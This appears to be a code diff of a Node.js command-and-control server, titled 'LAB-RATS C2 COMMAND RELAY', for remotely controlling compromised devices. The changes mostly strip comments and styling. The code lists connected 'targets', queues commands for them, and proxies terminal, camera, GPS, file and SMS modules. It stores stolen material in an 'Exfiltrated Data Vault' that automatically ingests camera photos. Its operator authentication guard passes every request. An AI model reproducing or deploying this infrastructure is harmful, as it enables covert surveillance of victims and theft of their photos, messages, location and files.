@@ -16,12 +16,9 @@ const PORT = process.env.PORT || 10000;
 const C2_PASSWORD = process.env.C2_PASSWORD || 'admin1337';
 let currentC2Password = C2_PASSWORD;
 
-// 1. REQUIRED ON RENDER: Trust Render's reverse proxy for rate limiting & secure cookies
 app.set('trust proxy', 1);
-
 app.use(helmet({ contentSecurityPolicy: false }));
 
-// 2. CORS Setup (Allows browser to send and receive HttpOnly cookies)
 app.use(cors({
   origin: process.env.FRONTEND_URL || true,
   credentials: true
@@ -33,7 +30,6 @@ app.use(express.urlencoded({ extended: true, limit: '50mb' }));
 
 app.use('/api/auth', authRoutes);
 
-// Example of a protected route on Render
 app.get('/api/profile', requireAuth, (req, res) => {
   res.json({ message: 'Authenticated on Render', userId: req.user.userId });
 });
@@ -99,7 +95,7 @@ app.use('/c2/downloads', express.static(UPLOADS_DIR));
 const devices = new Map();
 const commandQueues = new Map();
 const pendingResponses = new Map();
-const longPollWaiters = new Map(); // deviceId -> Array of res objects
+const longPollWaiters = new Map(); 
 const exfiltratedFiles = [];
 
 const DATA_FILE = path.join(__dirname, 'devices.json');
@@ -449,7 +445,6 @@ function handleTunnelResponse(req, res) {
         pendingResponses.delete(data.id);
         const buf = Buffer.from(data.payload || '', 'base64');
 
-        // Automatically ingest camera photo payloads into Exfiltrated Data Vault
         if (pending.path && pending.path.includes('/camera/photo') && buf.length > 1000) {
             try {
                 const targetDeviceId = pending.deviceId || data.deviceId || 'Target';
@@ -485,7 +480,7 @@ function handleTunnelResponse(req, res) {
 app.post('/tunnel-response', handleTunnelResponse);
 app.post('/checkin/tunnel-response', handleTunnelResponse);
 
-// Endpoint for Target System Monitor Metrics (Single Target Dashboard Isolation)
+// Endpoint for Target System Monitor Metrics
 app.get(['/terminal/targets', '/proxy/terminal/targets'], (req, res) => {
     let deviceId = req.query.deviceId || getCookie(req.headers?.cookie, 'c2_target_device') || lastActiveDeviceId;
     let dev = deviceId ? devices.get(deviceId) : null;
@@ -530,7 +525,6 @@ app.get(['/terminal/targets', '/proxy/terminal/targets'], (req, res) => {
 });
 
 // AUTHENTICATION GUARD MIDDLEWARE FOR OPERATOR ROUTES
-// Bypassed: Authentication is handled exclusively on-device via PasswordHasher / FirebaseConfig
 app.use((req, res, next) => {
     return next();
 });
@@ -683,48 +677,16 @@ app.get('/', (req, res) => {
     <title>LAB-RATS | C2 COMMAND RELAY</title>
     <link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
     <link rel="stylesheet" href="/c2/style.css?v=${Date.now()}">
-    <style>
-        .c2-header-img {
-            width: 59.8% !important;
-            max-width: 656px !important;
-            height: auto !important;
-            margin-top: 0px !important;
-            margin-bottom: 20px !important;
-            margin-left: auto !important;
-            margin-right: auto !important;
-            display: block !important;
-            transform: scale(1.10, 1.03) !important;
-            object-fit: contain !important;
-            position: relative !important;
-            top: 0 !important;
-        }
-        @media (max-width: 768px) {
-            .container { padding-top: 15px !important; }
-            .header { width: 100% !important; margin: 0 auto !important; padding: 0 !important; }
-            .c2-header-img, .header img { transform: none !important; width: 98% !important; max-width: 470px !important; height: auto !important; margin: -10px auto 5px auto !important; display: block !important; }
-            .header div { margin-top: 0px !important; font-size: 0.55rem !important; letter-spacing: 1px !important; }
-            .nav { margin-top: 10px !important; }
-            .card { margin-top: 10px !important; }
-        }
-        @media (min-width: 1024px) { body { zoom: 0.9; } }
-        .container { max-width: 1400px !important; width: 95% !important; margin: 0 auto !important; }
-        .card { padding: 22px !important; overflow: visible !important; width: 100% !important; }
-        table { width: 100% !important; border-collapse: separate !important; border-spacing: 0 6px !important; table-layout: auto !important; }
-        th { padding: 10px 10px !important; color: var(--neon-cyan) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.78rem !important; letter-spacing: 1px !important; text-transform: uppercase !important; white-space: nowrap !important; vertical-align: middle !important; }
-        td { padding: 10px 10px !important; font-size: 0.78rem !important; white-space: nowrap !important; vertical-align: middle !important; }
-    </style>
 </head>
 <body>
-    <div class="container" style="padding-top: 2cm !important;">
-        <div class="header" style="text-align:center; padding-top: 0px !important; margin-bottom: 0;">
-            <img src="/c2/header_dashboard_v160.png?v=${Date.now()}" class="c2-header-img" alt="LAB-RATS Header">
-            <div style="font-size: 0.6rem; color: var(--neon-cyan); letter-spacing: 3px; text-transform: uppercase; margin-top: 0px; margin-bottom: 8px; text-align: center;">SYSTEM STATUS: <span style="color:#39ff14;">ONLINE</span> &nbsp;//&nbsp; ACTIVE TARGETS: <span style="color:#00f2ff; font-weight:bold;">${onlineCount} / ${deviceList.length}</span> &nbsp;//&nbsp; TIMEZONE: <span id="c2-tz-display" style="color:#ffff00;">${getLocalTimezoneDisplay()}</span></div>
-            <script>try { const tz = Intl.DateTimeFormat().resolvedOptions().timeZone; if (tz) { const el = document.getElementById('c2-tz-display'); if (el) el.textContent = tz; } } catch(e) {}</script>
+    <div class="container">
+        <div class="header" style="text-align:center; margin-bottom: 20px;">
+            <div style="font-size: 0.7rem; color: var(--text-muted); letter-spacing: 2px; text-transform: uppercase; margin-bottom: 8px;">SYSTEM STATUS: <span style="color:#39ff14;">ONLINE</span> &nbsp;//&nbsp; ACTIVE TARGETS: <span style="color:#00f2ff; font-weight:bold;">${onlineCount} / ${deviceList.length}</span> &nbsp;//&nbsp; TIMEZONE: <span style="color:#ffff00;">${getLocalTimezoneDisplay()}</span></div>
         </div>
 
-        <div class="card" style="margin-top: 0px !important; border-left: 3px solid var(--neon-cyan); padding-bottom: 20px !important; margin-bottom: 25px !important;">
-            <h2 style="text-align: center; color: var(--neon-cyan); margin-bottom: 20px;">CONNECTED_TARGETS</h2>
-            <div style="width: 100%; overflow-x: auto; margin-bottom: 15px;">
+        <div class="card" style="margin-top: 0px;">
+            <h2 style="text-align: center; color: var(--text-main); margin-bottom: 20px;">CONNECTED TARGETS</h2>
+            <div style="width: 100%; overflow-x: auto;">
                 <table>
                     <thead>
                         <tr>
@@ -744,16 +706,15 @@ app.get('/', (req, res) => {
                     </tbody>
                 </table>
             </div>
-            <div style="text-align: center; margin-top: 15px; margin-bottom: 10px; clear: both; width: 100%;">
-                <button class="btn btn-small" onclick="location.reload()" style="background: #000 !important; border-color: var(--neon-green) !important; color: var(--neon-green) !important; padding: 10px 25px !important; font-size: 0.75rem !important; display: inline-block !important; margin: 0 auto !important; border-radius: 12px !important; font-weight: bold !important; width: auto !important; max-width: none !important; height: auto !important; position: relative !important; z-index: 10 !important;">REFRESH TARGETS</button>
+            <div style="text-align: center; margin-top: 20px;">
+                <button class="btn" onclick="location.reload()">REFRESH TARGETS</button>
             </div>
         </div>
 
-        <!-- EXFILTRATED DATA VAULT CARD -->
-        <div class="card" style="margin-top: 25px; border-left: 3px solid var(--neon-cyan);">
+        <div class="card" style="margin-top: 25px;">
             <div style="text-align: center; margin-bottom: 20px;">
-                <h2 style="margin: 0 auto 5px auto; color: var(--neon-cyan); text-align: center;">EXFILTRATED_DATA_VAULT</h2>
-                <span style="font-size: 0.7rem; color: #aaa; display: block; text-align: center;">TOTAL PAYLOADS: <b style="color: var(--neon-green);">${exfiltratedFiles.length}</b></span>
+                <h2 style="margin: 0 auto 5px auto; color: var(--text-main); text-align: center;">EXFILTRATED DATA VAULT</h2>
+                <span style="font-size: 0.75rem; color: var(--text-muted); display: block; text-align: center;">TOTAL PAYLOADS: <b style="color: var(--neon-green);">${exfiltratedFiles.length}</b></span>
             </div>
             <div style="width: 100%;">
                 <table>
@@ -772,12 +733,11 @@ app.get('/', (req, res) => {
                 </table>
             </div>
             <div style="text-align: center; margin-top: 20px;">
-                <button class="btn" onclick="location.reload()" style="padding: 10px 30px; font-size: 0.75rem; display: inline-block; margin: 0 auto;">REFRESH VAULT</button>
+                <button class="btn" onclick="location.reload()">REFRESH VAULT</button>
             </div>
         </div>
 
-        <!-- FOOTER CARD -->
-        <div class="card footer-card" style="text-align: center; color: var(--neon-cyan); font-size: 0.7rem; margin-top: 50px; margin-bottom: 25px; font-family: 'Orbitron', sans-serif; letter-spacing: 1px; line-height: 1.5; padding: 18px 20px;">
+        <div class="card footer-card" style="text-align: center; color: var(--text-muted); font-size: 0.75rem; margin-top: 50px; margin-bottom: 25px; padding: 18px 20px;">
             &copy;K4N3CO.LABS 2026 &nbsp;//&nbsp; "The one's who MIND don't matter... The one's who MATTER don't mind..." &nbsp;//&nbsp; Push the Limits
         </div>
     </div>
@@ -891,13 +851,12 @@ app.get('/', (req, res) => {
     res.send(html);
 });
 
-// Catch-All Device Proxy Handler (Proxies all module tabs: /terminal, /ghost, /camera, /gps, /files, /sms, etc.)
+// Catch-All Device Proxy Handler
 app.all('*', (req, res) => {
     if (req.path === '/favicon.ico') return res.status(404).end();
 
     let deviceId = req.query.deviceId || getCookie(req.headers.cookie, 'c2_target_device') || lastActiveDeviceId;
 
-    // Fallback: Pick the most recently active checked-in device
     if (!deviceId && devices.size > 0) {
         let latestDevice = null;
         let latestTime = 0;
@@ -969,7 +928,7 @@ const WebSocket = require('ws');
 const server = http.createServer(app);
 const wss = new WebSocket.Server({ server, path: '/ws' });
 
-// 25s Ping/Pong Keep-Alive Interval to prevent Render / Railway / Fly.io proxy timeouts
+// 25s Ping/Pong Keep-Alive Interval
 const wsKeepAliveInterval = setInterval(() => {
     wss.clients.forEach(ws => {
         if (ws.isAlive === false) return ws.terminate();
